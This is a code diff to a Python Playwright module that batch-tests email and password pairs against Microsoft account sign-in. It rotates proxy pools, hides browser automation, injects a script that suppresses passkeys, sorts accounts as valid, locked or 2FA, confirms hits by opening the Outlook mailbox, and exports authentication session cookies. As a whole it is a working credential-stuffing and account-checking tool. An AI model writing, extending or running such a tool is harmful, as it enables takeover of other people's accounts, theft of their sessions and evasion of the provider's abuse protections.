@@ -19,37 +19,31 @@ The page offers a passkey as the FIRST factor and paints
 navigator.credentials.get(), and a headless Chromium has no platform
 authenticator to answer it, so the promise NEVER SETTLES. The password input is
 not in the DOM until it does. Clicking the "Use your password" span therefore
-races a promise that never resolves - which is exactly what the first live run
-showed: two of three accounts never produced a field.
+races a promise that never resolves.
 
-So the block happens before any page script runs, with an init script that:
-
-  * makes PublicKeyCredential.isUserVerifyingPlatformAuthenticatorAvailable()
-    resolve to false, so Microsoft does not offer the passkey at all;
-  * makes isConditionalMediationAvailable() resolve to false;
-  * makes navigator.credentials.get() and .create() reject at once with
-    NotAllowedError, so a passkey attempt that does fire falls through in
-    milliseconds instead of hanging.
-
-The span click is kept as a second layer, and the "Sign in another way" route as
-a third. None of them is load-bearing on its own any more.
+So the block happens before any page script runs, with an init script that makes
+the platform authenticator report unavailable and makes credentials.get() and
+.create() reject at once with NotAllowedError. The span click is a second layer
+and the "Sign in another way" route a third.
 
 PASSKEY FAILURE IS A RECOVERABLE PAGE, NOT A REJECTION
 -----------------------------------------------------
-When the shim rejects credentials.get() on an account that HAS a passkey,
-Microsoft paints "We couldn't sign you in ... with a passkey" with a "Try again"
-button. That page carries the words "try again", and `_BADPW` used to match it -
-so a passkey account was read as a wrong password, retried, and confirmed
-invalid. "try again" is out of `_BADPW`; the page has its own group,
-`_PASSKEY_ERR`, and `_settle` returns a `passkey` token that `_login_once`
-recovers from by clicking "Sign in another way" and re-entering the password.
-Bounded to PASSKEY_RECOVER tries, then handed to the mailbox proof.
+"We couldn't sign you in ... with a passkey" and "Face, fingerprint, PIN or
+security key" appear AFTER a correct password. Both carry "try again" or
+"passkey", and `_BADPW` used to match "try again" - so a passkey account was
+read as a wrong password and confirmed invalid. "try again" is out of `_BADPW`;
+those pages have their own group, `_PASSKEY_ERR`, and `_settle` returns a
+`passkey` token the caller recovers from. Bounded to PASSKEY_RECOVER.
+
+THE ESCAPE IS NOT ALWAYS A BUTTON
+---------------------------------
+"Sign in another way" is a LINK on the fingerprint screen. `_click_escape` tries
+button, then link, then plain text.
 
 MODE
 ----
   block    shim on, no authenticator  - password only (default)
-  passkey  shim off, CDP virtual authenticator registered - a WebAuthn call
-           answers or fails fast instead of hanging
+  passkey  shim off, CDP virtual authenticator registered
 
 VERDICT CONTRACT
 ----------------
@@ -59,77 +53,85 @@ VERDICT CONTRACT
   twofa     password accepted, a REAL second factor is demanded
   error     transport, timeout, browser or proxy - not an account fact
 
-A password submit alone is never proof. Every non-rejected outcome goes on to
-open the mailbox, and only that is allowed to return `valid`.
+THE MAILBOX PROOF IS A DOM PROOF, AND IT RETRIES
+------------------------------------------------
+The mailbox has to show a marker AND hold it for MAIL_STABLE seconds AND stay
+off every login host. A bounce at any point fails.
 
-THE MAILBOX PROOF IS A DOM PROOF
---------------------------------
-"the url contains outlook.live.com" is not proof: OWA serves the shell at that
-url before a client-side bounce. The mailbox now has to show a marker
-(`[data-app-section="MailList"]`, `#folderPaneHeaderBar`, ...) AND hold it for
-MAIL_STABLE seconds AND stay off every login host. A bounce at any point fails.
+Two things used to end a good account early. `ERR_ABORTED` - a goto fired while
+the login page was still redirecting - is now retried MAIL_GOTO_TRIES times. And
+`outlook.live.com/mail/0/` can land on the www.microsoft.com marketing page when
+OWA's silent auth answers `interaction_required`; that is named as an
+interstitial, the mail URL is retried once, and then it fails fast instead of
+burning the whole 30 s budget on a page that will never show a mailbox.
 
-LOGIN HOSTS
------------
-login.live.com, login.microsoft.com and login.microsoftonline.com all appear in
-a real sign-in - the passkey screens are served from login.microsoft.com. They
-are one tuple, `_LOGIN_HOSTS`, so "still on a login host" means the same thing
-everywhere.
+LOGIN HOSTS AND INTERSTITIALS
+-----------------------------
+login.live.com, login.microsoft.com and login.microsoftonline.com are one tuple,
+`_LOGIN_HOSTS`. The marketing page is `_INTERSTITIAL`. "Still on a login host"
+and "on the marketing page" each mean one thing everywhere.
 
 ONE-SHOT RETRY ON A REJECTION
 -----------------------------
-A web sign-in can be refused for reasons that are not the password: a form POST
-that lost its React state, or the risk engine answering a bot-looking session.
-A single refusal is therefore not a verdict. `login()` runs the whole flow
-again on a fresh page load once, and only a second refusal returns `invalid`.
-The detail says which attempt decided it.
+A single refusal is not a verdict. `login()` re-runs the whole flow once on a
+fresh load, and only a second refusal returns `invalid`.
 
 "HELP US PROTECT YOUR ACCOUNT" IS NOT 2FA
 -----------------------------------------
-It is a recovery nudge shown AFTER a correct password, and the mailbox opens
-straight through it. It has its own bucket now instead of being folded into the
-real second-factor table, which is what produced the self-contradictory
-"second factor required / mailbox opened" line. The account.live.com
-"Is your security info still accurate?" screen is the same nudge.
+It is a recovery nudge shown after a correct password and the mailbox opens
+straight through it. It has its own bucket. The account.live.com "Is your
+security info still accurate?" screen is the same nudge.
+
+PROXY ROTATION AND TRANSPORT RETRY
+----------------------------------
+A proxy is fixed at browser launch, so a browser is launched per ACCOUNT.
+`sticky` keeps one node per account; otherwise a node is taken from a rotating
+cursor. A transport `error` is retried on a DIFFERENT node, TRANSPORT_TRIES
+times, before it is recorded. Picking once per worker made `sticky=False` rotate
+nothing and let one dead node cost a whole chunk.
 
 KEY COOKIES
 -----------
-`__Host-MSAAUTH` is the current auth token and `amsc` the MSAL artifact. The old
-`MSPAuth` is largely retired. The key export is ordered session-first and
-`MUID`/`buid` - device ids, not session - come last, so the key COUNT means
-something.
+`__Host-MSAAUTH` is the current auth token and `amsc` the MSAL artifact.
+`msal.cache.encryption` is set by OWA itself and belongs to the proof, not to a
+warning. The key export is ordered session-first.
 
 PROXY HEALTH GATE
 -----------------
-`pool_health()` probes the pool over TCP and `gate_pool()` turns that into a
-pass/block. A pool with nothing alive, or alive below a floor, blocks the run -
-because a run through a dead pool reports `error` for every account and proves
-nothing about a single password. No proxies at all is a pass: that is direct.
+Two stages: a parallel TCP screen over the pool, then a real HTTPS request
+through an evenly spaced SAMPLE of the survivors. TCP alone is a lie - a node
+that accepts a socket can still refuse CONNECT, which is what let a 140-line
+pool pass a green gate and then time out three accounts.
 
 WEBSHARE
 --------
-A WEBSHARE key is an API TOKEN, not a user:pass pair. `webshare_pull()` mirrors
-app.py block 077 fetch_ws(): the proxy list endpoint is paginated under
-`Authorization: Token <key>` and the address/port/username/password come back as
-JSON, composed here into the one shape the rest of this module dials. Oxylabs
-secrets are already literal lines and need no pull.
+A WEBSHARE key is an API TOKEN, not a user:pass pair; the list endpoint is
+paginated under `Authorization: Token <key>`, mirroring app.py block 077.
 
 TRACE
 -----
-`login()` takes a `trace(level, msg)` callback and calls it at every step, every
-selector match, every escape attempt, every URL change and every decision. The
-caller decides where that goes. Nothing is traced into this module.
+`login()` takes a `trace(level, msg)` callback at every step. The caller decides
+where it goes and which thread paints it.
 
 INSPECTOR (DEBUG MODE)
 ----------------------
-`inspect_one()` runs one account with a recorder attached and writes a bundle
+`run_batch(inspect=...)` attaches a recorder to EACH account in the run, and
+`inspect_one()` does the same for a single account. A recorder writes a bundle
 next to the trace: console + pageerror + requestfailed, a network log, DOM
 snapshots, a click map of every visible control with a CSS path and a box, an
 overlay screenshot per checkpoint, script/style/iframe inventory, resource
-timings and storage keys. `zip_bundle()` packs it. `click` replays a click by
-map index or selector and re-captures. It is the headless equivalent of the
-Elements / Console / Network / Sources / Resources panes, and it is off unless
-asked for.
+timings and storage keys. `zip_bundle()` packs it and `click` replays a click by
+map index or selector.
+
+WHICH CAPTURES, AND WHICH SCREENSHOTS
+-------------------------------------
+`capture` is a set drawn from console / network / elements / sources /
+resources; console, network and elements are the defaults and the other two cost
+real time. `shot_statuses` is a set of FINAL STATUSES - take screenshots only
+for accounts that end in one of them. An empty set means never touch the
+screenshot path at all. Shots are written as they happen so a live panel can
+show them, then pruned at the end when the outcome is known and the account is
+not in the set.
 """
 
 from __future__ import annotations
@@ -161,18 +163,18 @@ MS_MAIL_URL = "https://outlook.live.com/mail/0/"
 
 WEBSHARE_API = "https://proxy.webshare.io/api/v2/proxy/list/"
 
-# Live ids as served today. The old i0116/i0118/idSIButton9 trio is gone from
-# the fluent build, so the legacy ids are trailing fallbacks only.
 SEL_EMAIL = ("#usernameEntry", "input[name='loginfmt']", "input[type='email']")
 SEL_PASSWORD = ("#passwordEntry", "input[name='passwd']", "input[type='password']")
 SEL_SUBMIT = ("button[type='submit'][data-testid='primaryButton']",
               "#idSIButton9", "button[type='submit']")
 
-PASSKEY_ESCAPES = (r"use your password", r"use my password",
+# Every route out of a passkey screen. The fluent build renders some of these as
+# links, not buttons - see _click_escape.
+PASSKEY_ESCAPES = (r"use your password", r"use my password", r"use a password",
+                   r"sign in with a password", r"password instead",
                    r"sign in another way", r"other ways to sign in",
                    r"try another way", r"more options")
 
-# Injected before any page script. See the module docstring.
 BLOCK_PASSKEY_JS = r"""
 (() => {
   try {
@@ -194,8 +196,6 @@ BLOCK_PASSKEY_JS = r"""
 })();
 """
 
-# Session-carrying cookies only, in the order they are worth reading.
-# __Host-MSAAUTH and amsc are the live ones; MUID/buid are device ids and last.
 KEY_COOKIE_ORDER = (
     "__Host-MSAAUTH", "ESTSAUTHPERSISTENT", "ESTSAUTH", "amsc",
     "x-ms-RefreshTokenCredential", "MSPAuth", "MSPProf", "MSPSecAuth", "WLSSC",
@@ -208,59 +208,71 @@ KEY_COOKIE_NAMES = frozenset(KEY_COOKIE_ORDER)
 # Cookies that only exist after a real authentication.
 AUTH_COOKIE_NAMES = frozenset({
     "__Host-MSAAUTH", "amsc", "ESTSAUTHPERSISTENT", "ESTSAUTH",
-    "x-ms-RefreshTokenCredential",
+    "x-ms-RefreshTokenCredential", "msal.cache.encryption",
 })
 
-# Proxy gate floors. 1 alive is the hard minimum; the fraction stops a run from
-# starting on a pool that is 95% dead and will spend its whole budget rotating.
+# Inspector capture types and the defaults. The cheap, high-value three are on;
+# sources and resources cost a page walk each.
+CAPTURES = ("console", "network", "elements", "sources", "resources")
+DEFAULT_CAPTURES = ("console", "network", "elements")
+# Statuses a screenshot may be kept for. "Unexpected" is the four that are not
+# a clean pass; an empty set never shoots at all.
+STATUSES = ("valid", "twofa", "invalid", "locked", "error")
+DEFAULT_SHOT_STATUSES = ("twofa", "invalid", "locked", "error")
+_STATUS_ALIAS = {"passkey": "twofa", "nudge": "twofa", "unknown": "error"}
+
 GATE_MIN_ALIVE = 1
 GATE_MIN_FRACTION = 0.15
 GATE_PROBE_TIMEOUT = 6.0
 GATE_PROBE_THREADS = 16
+CONNECT_SAMPLE = 12
+CONNECT_TIMEOUT = 8.0
+CONNECT_THREADS = 6
 
-# How many independent sign-in attempts before a rejection is called invalid.
 ATTEMPTS = 2
-# How many passkey-failure recoveries inside ONE attempt.
 PASSKEY_RECOVER = 2
-# How long the in-flight sign-in POST is given before the mailbox is opened
-# anyway, instead of burning the whole settle budget on it.
+TRANSPORT_TRIES = 2
 POST_SRF_GRACE = 8.0
-# How long a mailbox marker has to hold before the session is called proven.
 MAIL_STABLE = 2.5
+MAIL_GOTO_TRIES = 3
+MAIL_INTERSTITIAL_RETRY = 1
 
 _NOACCT = ("couldn't find an account", "doesn't exist", "no account",
            "not a valid", "isn't registered")
 _LOCK = ("locked", "suspended", "blocked", "unusual activity",
          "we've noticed some unusual", "temporarily blocked")
-# A REAL second factor. "help us protect your account" is deliberately NOT here.
 _2FA = ("approve sign in", "approve the sign-in", "enter code", "enter the code",
         "verification code", "verify your email", "send a code to",
         "we sent a code", "we'll send a code", "send code", "almost there",
         "already have a code", "already received a code", "two-step", "two step",
         "authenticator", "verify your identity")
-# A post-password recovery nudge. The mailbox opens straight through it.
 _NUDGE = ("help us protect your account", "add a phone", "keep your account secure",
           "add recovery", "protect your account", "security info")
 # A password rejection. "try again" is NOT here - the passkey error page says it.
 _BADPW = ("that password is incorrect", "account or password is incorrect",
           "your account or password is incorrect", "incorrect", "doesn't match",
           "wrong password")
-# A passkey state: offered, awaiting, or failed. Recoverable, not terminal.
 _PASSKEY = ("signing in with your passkey", "verifying", "use your passkey",
             "sign in in another way", "sign in another way", "passkey",
             "face, fingerprint", "security key", "couldn't sign you in",
             "couldn't sign in")
-# The subset that means the passkey ATTEMPT failed and a password route exists.
 _PASSKEY_ERR = ("couldn't sign you in", "couldn't sign in", "with your passkey",
                 "face, fingerprint")
 _SUCCESS_HOSTS = ("outlook.live.com", "outlook.office365.com",
                   "account.microsoft.com", "outlook.office.com")
-# Every host a sign-in can be sitting on. The passkey screens come from
-# login.microsoft.com, so this is not just login.live.com.
 _LOGIN_HOSTS = ("login.live.com", "login.microsoft.com",
                 "login.microsoftonline.com")
+# The marketing page OWA bounces to when its silent auth answers
+# interaction_required. Not a mailbox, and not an unknown page either.
+_INTERSTITIAL = ("www.microsoft.com", "microsoft.com/en-us/microsoft-365")
 
 _LOCK_IO = threading.Lock()
+
+
+def _map_status(status):
+    """Collapse a detail status onto the five the UI offers."""
+    s = str(status or "error").lower()
+    return _STATUS_ALIAS.get(s, s)
 
 
 # --------------------------------------------------------------------- helpers
@@ -269,7 +281,6 @@ def available():
 
 
 def chromium_ready(install=True):
-    """(ready, note). Installs Chromium once into the Playwright cache."""
     if sync_playwright is None:
         return False, "playwright is not installed (pip install playwright)"
     root = os.path.expanduser(os.path.join("~", ".cache", "ms-playwright"))
@@ -295,7 +306,6 @@ def chromium_ready(install=True):
 
 
 def parse_proxy(line):
-    """'host:port', 'user:pass@host:port' or a full URL -> Playwright proxy dict."""
     raw = (line or "").strip()
     if not raw or raw.startswith("#"):
         return None
@@ -325,7 +335,6 @@ def parse_proxy(line):
 
 
 def clean_proxies(lines):
-    """(usable, rejected) from raw lines."""
     good, bad = [], []
     for line in lines or []:
         if not (line or "").strip():
@@ -338,12 +347,7 @@ def clean_proxies(lines):
 
 
 def probe_proxies(lines, timeout=GATE_PROBE_TIMEOUT, threads=GATE_PROBE_THREADS):
-    """TCP reachability per proxy, in parallel. [(line, ok, note)] in order.
-
-    TCP only, no browser and no CONNECT: this is a liveness screen, not a
-    credential test. A node that accepts TCP can still 407 - that is the app's
-    job, not this one's.
-    """
+    """TCP reachability per proxy, in parallel. [(line, ok, note)] in order."""
     items = list(lines or [])
     if not items:
         return []
@@ -370,17 +374,71 @@ def probe_proxies(lines, timeout=GATE_PROBE_TIMEOUT, threads=GATE_PROBE_THREADS)
     return [r for r in rows if r]
 
 
-def pool_health(lines, timeout=GATE_PROBE_TIMEOUT, threads=GATE_PROBE_THREADS):
-    """{total, alive, dead, fraction, rows} for a pool."""
+def _proxy_url(conf):
+    url = conf.get("server") or ""
+    if conf.get("username"):
+        scheme, _, rest = url.partition("://")
+        url = "%s://%s:%s@%s" % (scheme, conf["username"],
+                                 conf.get("password") or "", rest)
+    return url
+
+
+def probe_connect(lines, timeout=CONNECT_TIMEOUT, threads=CONNECT_THREADS):
+    """Push a real HTTPS request through each given proxy. [(line, ok, note)]."""
+    items = list(lines or [])
+    if requests is None or not items:
+        return []
+    rows = [None] * len(items)
+
+    def one(i):
+        line = items[i]
+        conf = parse_proxy(line)
+        if conf is None:
+            rows[i] = (line, False, "does not parse")
+            return
+        started = time.time()
+        try:
+            resp = requests.get(
+                MS_LOGIN_URL, proxies={"http": _proxy_url(conf),
+                                       "https": _proxy_url(conf)},
+                timeout=timeout, stream=True,
+                headers={"User-Agent": "Mozilla/5.0"})
+            code = resp.status_code
+            try:
+                resp.close()
+            except Exception:
+                pass
+            rows[i] = (line, 200 <= code < 500,
+                       "https %d in %.0f ms" % (code, (time.time() - started) * 1000))
+        except Exception as exc:
+            rows[i] = (line, False, "%s" % type(exc).__name__)
+
+    with ThreadPoolExecutor(max_workers=max(1, min(int(threads or 6),
+                                                  len(items)))) as ex:
+        list(ex.map(one, range(len(items))))
+    return [r for r in rows if r]
+
+
+def pool_health(lines, timeout=GATE_PROBE_TIMEOUT, threads=GATE_PROBE_THREADS,
+                sample=CONNECT_SAMPLE):
+    """TCP over the pool, HTTPS over an evenly spaced sample of the survivors."""
     rows = probe_proxies(lines, timeout, threads)
     total = len(rows)
     alive = sum(1 for r in rows if r[1])
+    alive_rows = [r[0] for r in rows if r[1]]
+    picked = []
+    if alive_rows and int(sample or 0) > 0:
+        step = max(1, len(alive_rows) // int(sample))
+        picked = alive_rows[::step][:int(sample)]
+    conn = probe_connect(picked) if picked else []
     return {"total": total, "alive": alive, "dead": total - alive,
-            "fraction": (alive / float(total)) if total else 0.0, "rows": rows}
+            "fraction": (alive / float(total)) if total else 0.0, "rows": rows,
+            "connect": conn, "connect_total": len(conn),
+            "connect_alive": sum(1 for r in conn if r[1])}
 
 
 def gate_pool(health, min_alive=GATE_MIN_ALIVE, min_fraction=GATE_MIN_FRACTION):
-    """(ok, code, message). code: direct | dead | thin | ok."""
+    """(ok, code, message). code: direct | dead | thin | connect | ok."""
     total = int((health or {}).get("total") or 0)
     alive = int((health or {}).get("alive") or 0)
     if total == 0:
@@ -395,19 +453,18 @@ def gate_pool(health, min_alive=GATE_MIN_ALIVE, min_fraction=GATE_MIN_FRACTION):
     if frac < float(min_fraction or 0):
         return False, "thin", "%d of %d reachable (%.0f%%), floor is %.0f%%" % (
             alive, total, frac * 100.0, float(min_fraction or 0) * 100.0)
-    return True, "ok", "%d of %d reachable (%.0f%%)" % (alive, total, frac * 100.0)
+    conn = int((health or {}).get("connect_total") or 0)
+    conn_ok = int((health or {}).get("connect_alive") or 0)
+    if conn and conn_ok == 0:
+        return False, "connect", ("TCP opens but 0 of %d sampled nodes carried "
+                                  "HTTPS - the browser would time out" % conn)
+    tail = (" - %d of %d sampled nodes carry HTTPS" % (conn_ok, conn)) if conn else ""
+    return True, "ok", "%d of %d reachable (%.0f%%)%s" % (
+        alive, total, frac * 100.0, tail)
 
 
 def webshare_pull(keys, max_pages=20, page_size=250, timeout=8.0):
-    """Proxy lines for every Webshare API key. (lines, notes).
-
-    Mirrors app.py block 077 fetch_ws() exactly: `mode=direct`, paginated, capped
-    at 20 pages, `Authorization: Token <key>`, stopping on the first non-200 or
-    when the page is short. A key is a TOKEN here, not a user:pass pair - the
-    endpoint returns the credential and it is composed into user:pass@ip:port.
-
-    Listing only. Nothing is validated; the gate and the browser do that.
-    """
+    """Proxy lines for every Webshare API key. (lines, notes)."""
     if requests is None:
         return [], ["requests is not installed"]
     out, notes = [], []
@@ -497,11 +554,6 @@ def to_netscape(cookies):
 
 
 def key_cookies(cookies):
-    """Session-carrying cookies, in KEY_COOKIE_ORDER.
-
-    Ordered and de-duplicated by name, so the count in the UI means "session
-    material", not "one device id".
-    """
     picked = {}
     for c in cookies or []:
         name = c.get("name")
@@ -543,7 +595,6 @@ def save_session(cookies, state, email, out_dir):
 
 
 def append_trace(path, line):
-    """Append one trace line to a file. Never raises."""
     if not path:
         return
     try:
@@ -558,13 +609,16 @@ def append_trace(path, line):
 
 
 def datetime_stamp():
-    return time.strftime("%H:%M:%S") + ".%03d" % int((time.time() % 1000) / 1000.0)
+    now = time.time()
+    return time.strftime("%H:%M:%S", time.localtime(now)) + ".%03d" % int(
+        (now % 1) * 1000)
 
 
 # --------------------------------------------------------------------- browser
 def _launch(playwright, proxy=None):
     args = ["--no-sandbox", "--disable-setuid-sandbox", "--disable-dev-shm-usage",
-            "--disable-blink-features=AutomationControlled"]
+            "--disable-blink-features=AutomationControlled",
+            "--enable-unsafe-swiftshader"]
     kw = {"headless": True, "args": args}
     if proxy:
         kw["proxy"] = proxy
@@ -572,7 +626,6 @@ def _launch(playwright, proxy=None):
 
 
 def _context(browser, mode="block"):
-    """A fresh context. `mode` is 'block' (shim) or 'passkey' (authenticator)."""
     ctx = browser.new_context(
         viewport={"width": 1366, "height": 820},
         user_agent=("Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
@@ -633,22 +686,43 @@ def _on_login_host(url):
     return any(h in u for h in _LOGIN_HOSTS)
 
 
+def _on_interstitial(url):
+    u = str(url or "").lower()
+    return any(h in u for h in _INTERSTITIAL)
+
+
+def _press(page, loc, budget_ms, t, pattern, how):
+    t("CLICK", "escape visible (%s): %r" % (how, pattern))
+    try:
+        loc.click(timeout=budget_ms)
+    except Exception:
+        loc.click(timeout=budget_ms, force=True)
+    t("CLICK", "escape clicked (%s): %r" % (how, pattern))
+    return pattern
+
+
 def _click_escape(page, t, budget_ms=1500):
-    """Click the first escape hatch on screen. Returns the pattern or None."""
+    """Click the first escape hatch on screen. Returns the pattern or None.
+
+    Button, then link, then a bare text match: "Sign in another way" is a link
+    on the fingerprint screen and a button-only search found nothing there.
+    """
     for pattern in PASSKEY_ESCAPES:
-        try:
-            loc = page.get_by_role("button", name=re.compile(pattern, re.I)).first
-            if not loc.count():
-                continue
-            t("CLICK", "escape visible: %r" % pattern)
+        for role in ("button", "link"):
             try:
-                loc.click(timeout=budget_ms)
-            except Exception:
-                loc.click(timeout=budget_ms, force=True)
-            t("CLICK", "escape clicked: %r" % pattern)
-            return pattern
-        except Exception as exc:
-            t("DOM", "escape %r not clickable: %s" % (pattern, type(exc).__name__))
+                loc = page.get_by_role(role, name=re.compile(pattern, re.I)).first
+                if not loc.count():
+                    continue
+                return _press(page, loc, budget_ms, t, pattern, role)
+            except Exception as exc:
+                t("DOM", "escape %r as %s not clickable: %s"
+                  % (pattern, role, type(exc).__name__))
+                continue
+        try:
+            loc = page.get_by_text(re.compile(pattern, re.I)).first
+            if loc.count():
+                return _press(page, loc, budget_ms, t, pattern, "text")
+        except Exception:
             continue
     return None
 
@@ -685,7 +759,6 @@ def _fill(page, selector, value, t):
 
 
 def _submit(page, t, field=None):
-    """Press the submit control, or Enter on the field. True when one landed."""
     for sel in SEL_SUBMIT:
         try:
             page.click(sel, timeout=5000)
@@ -704,7 +777,6 @@ def _submit(page, t, field=None):
 
 
 def _wait_password(page, t, budget=25.0):
-    """Wait for a visible password field, taking every escape on the way."""
     end = time.time() + budget
     clicked = 0
     while time.time() < end:
@@ -719,7 +791,7 @@ def _wait_password(page, t, budget=25.0):
         body = _body(page)
         if any(sig in body for sig in _PASSKEY):
             t("WARN", "passkey screen present")
-            _probe(page, "passkey-screen", shot=False)
+            _probe(page, "passkey-screen", kind="signal", shot=True)
         if clicked < 10:
             if _click_escape(page, t):
                 clicked += 1
@@ -739,15 +811,10 @@ def _wait_password(page, t, budget=25.0):
 
 
 def _settle(page, t, budget=30.0):
-    """Poll after the password submit until something terminal is on screen.
+    """Poll after the submit until something terminal is on screen.
 
-    Returns a TOKEN, not a verdict:
-      left | kmsi | no-account | locked | 2fa | nudge | bad-password |
-      passkey | post-srf | timeout
-
-    `passkey` is RECOVERABLE and is handed back to the caller to retry the
-    password. `post-srf` is the sign-in POST still in flight - it gets
-    POST_SRF_GRACE and then the mailbox proof instead of the whole budget.
+    Returns a TOKEN: left | kmsi | no-account | locked | 2fa | nudge |
+    bad-password | passkey | post-srf | timeout.
     """
     end = time.time() + budget
     srf_since = None
@@ -766,7 +833,7 @@ def _settle(page, t, budget=30.0):
             hit = next((s for s in group if s in body), None)
             if hit:
                 t("DOM", "signal: %s (%r)" % (token, hit))
-                _probe(page, "signal-%s" % token, shot=True)
+                _probe(page, "signal-%s" % token, kind="signal", shot=True)
                 return token
         if "post.srf" in url:
             if srf_since is None:
@@ -800,7 +867,7 @@ def _read_outcome(page, t):
     for sig in _2FA:
         if sig in body:
             return "twofa", "second factor demanded"
-    # Before _BADPW, and before _NUDGE: the passkey page carries "try again".
+    # Before _BADPW and _NUDGE: the passkey page carries "try again".
     for sig in _PASSKEY_ERR:
         if sig in body:
             return "passkey", "passkey attempt failed, password route exists"
@@ -815,8 +882,6 @@ def _read_outcome(page, t):
     return "unknown", "unrecognised page: %s" % (page.url or "?")
 
 
-# The mailbox is proven on its DOM, not on its URL: OWA serves the shell at
-# outlook.live.com before any client-side bounce.
 _MAIL_MARKERS = ('[data-app-section="MailList"]', "#folderPaneHeaderBar",
                  'button[aria-label="New mail"]', 'button[title="New mail"]',
                  '[data-automationid="MailList"]')
@@ -846,26 +911,71 @@ def _has_auth_cookie(ctx):
     return bool(names & AUTH_COOKIE_NAMES)
 
 
+def _goto_mailbox(page, t, budget_ms=30000):
+    """Navigate to the mailbox, retrying an aborted navigation. (ok, error).
+
+    ERR_ABORTED means the previous page was still redirecting. It is not the
+    account and not the proxy, and one shot of it used to end the proof.
+    """
+    try:
+        page.wait_for_load_state("domcontentloaded", timeout=5000)
+    except Exception:
+        pass
+    last = None
+    for n in range(1, MAIL_GOTO_TRIES + 1):
+        try:
+            page.goto(MS_MAIL_URL, wait_until="commit", timeout=budget_ms)
+            if n > 1:
+                t("OK", "mailbox goto succeeded on attempt %d" % n)
+            return True, None
+        except Exception as exc:
+            last = exc
+            aborted = "ERR_ABORTED" in str(exc)
+            t("WARN", "mailbox goto %d/%d failed (%s%s)"
+              % (n, MAIL_GOTO_TRIES, type(exc).__name__,
+                 ", aborted" if aborted else ""))
+            if n >= MAIL_GOTO_TRIES:
+                break
+            time.sleep(1.2 if aborted else 0.6)
+    return False, last
+
+
 def _confirm_mailbox(page, t, budget=30.0):
     """Open the mailbox and prove the session on its DOM. (ok, detail)."""
     t("NAV", "opening the mailbox to prove the session")
-    _probe(page, "mailbox-open", shot=False)
-    try:
-        page.goto(MS_MAIL_URL, wait_until="domcontentloaded", timeout=45000)
-    except Exception as exc:
+    _probe(page, "mailbox-open", kind="signal", shot=False)
+    ok, exc = _goto_mailbox(page, t)
+    if not ok:
         return False, "mailbox navigation failed: %s" % exc
     end = time.time() + budget
     stable_since = None
+    retried = 0
     while time.time() < end:
         url = (page.url or "").lower()
         if _on_login_host(url):
             t("BAD", "bounced back to sign-in")
-            _probe(page, "mailbox-bounce", shot=True)
+            _probe(page, "mailbox-bounce", kind="signal", shot=True)
             return False, "bounced back to sign-in"
         if _password_visible(page):
             t("BAD", "password field on the mailbox URL")
-            _probe(page, "mailbox-password", shot=True)
+            _probe(page, "mailbox-password", kind="signal", shot=True)
             return False, "bounced back to a password field"
+        if _on_interstitial(url):
+            # OWA's silent auth answered interaction_required and dropped us on
+            # the marketing page. It never grows a mailbox - name it, try the
+            # mail URL once more, then fail instead of waiting the budget out.
+            _probe(page, "mailbox-interstitial", kind="signal", shot=True)
+            if retried < MAIL_INTERSTITIAL_RETRY:
+                retried += 1
+                t("WARN", "landed on the microsoft.com interstitial - OWA silent "
+                          "auth did not complete, retrying the mail URL (%d/%d)"
+                  % (retried, MAIL_INTERSTITIAL_RETRY))
+                time.sleep(1.5)
+                ok2, _exc2 = _goto_mailbox(page, t)
+                if ok2:
+                    continue
+            t("BAD", "mailbox never loaded, stuck on the microsoft.com interstitial")
+            return False, "bounced to the microsoft.com interstitial"
         if any(h in url for h in _SUCCESS_HOSTS):
             mark = _mail_marker(page)
             if mark:
@@ -880,13 +990,13 @@ def _confirm_mailbox(page, t, budget=30.0):
                     if ctx is not None and not _has_auth_cookie(ctx):
                         t("WARN", "mailbox drew but carries no auth cookie")
                     t("OK", "mailbox proven (%s, held %.1fs)" % (mark, MAIL_STABLE))
-                    _probe(page, "mailbox-proven", shot=True)
+                    _probe(page, "mailbox-proven", kind="outcome", shot=True)
                     return True, "mailbox opened (%s)" % mark
             else:
                 stable_since = None
         time.sleep(0.5)
     t("WARN", "mailbox did not settle")
-    _probe(page, "mailbox-timeout", shot=True)
+    _probe(page, "mailbox-timeout", kind="signal", shot=True)
     return False, "mailbox did not load"
 
 
@@ -900,7 +1010,7 @@ def _login_once(page, email, password, mode, t):
         t("BAD", "login page unreachable: %s" % exc)
         return "error", "could not open the login page: %s" % exc
     t("NAV", "at %s" % page.url)
-    _probe(page, "landing", shot=True)
+    _probe(page, "landing")
 
     if mode == "passkey":
         ok = _virtual_authenticator(page.context, page)
@@ -924,7 +1034,7 @@ def _login_once(page, email, password, mode, t):
         if not _fill(page, email_sel, email, t):
             return "error", "could not fill the address"
         t("STEP", "address filled")
-        _probe(page, "address-filled", shot=True)
+        _probe(page, "address-filled")
 
         took = None
         for _ in range(2):
@@ -952,7 +1062,7 @@ def _login_once(page, email, password, mode, t):
                     break
                 except Exception:
                     continue
-        _probe(page, "after-next", shot=True)
+        _probe(page, "after-next")
 
     if not _wait_password(page, t, 30):
         body = _body(page)
@@ -970,14 +1080,12 @@ def _login_once(page, email, password, mode, t):
     if not _fill(page, pw_sel, password, t):
         return "error", "could not fill the password"
     t("STEP", "password filled")
-    _probe(page, "password-filled", shot=True)
+    _probe(page, "password-filled")
 
     if not _submit(page, t, pw_sel):
         return "error", "could not submit the password"
-    _probe(page, "submitted", shot=True)
+    _probe(page, "submitted")
 
-    # The passkey page can land AFTER the submit. It is recoverable: take the
-    # escape, re-enter the password, bounded.
     token = _settle(page, t, 30)
     recoveries = 0
     while token == "passkey" and recoveries < PASSKEY_RECOVER:
@@ -994,7 +1102,7 @@ def _login_once(page, email, password, mode, t):
         if not again or not _fill(page, again, password, t):
             t("WARN", "could not re-enter the password")
             break
-        _probe(page, "passkey-retry-%d" % recoveries, shot=True)
+        _probe(page, "passkey-retry-%d" % recoveries, kind="signal")
         if not _submit(page, t, again):
             break
         token = _settle(page, t, 30)
@@ -1013,15 +1121,11 @@ def _login_once(page, email, password, mode, t):
 
     status, detail = _read_outcome(page, t)
     t("STEP", "read as %s (%s)" % (status, detail))
-    _probe(page, "outcome-%s" % status, shot=True)
+    _probe(page, "outcome-%s" % status, kind="outcome")
 
-    # EVERY non-rejected outcome is proven on the mailbox. A 2FA read that never
-    # opened the mailbox is a guess, not an answer.
     if status in ("valid", "twofa", "nudge", "passkey", "unknown"):
         ok, why = _confirm_mailbox(page, t)
         if ok:
-            if status == "valid":
-                return "valid", detail + " / " + why
             return "valid", detail + " / " + why
         if status == "valid":
             return "twofa", "password accepted, mailbox blocked: " + why
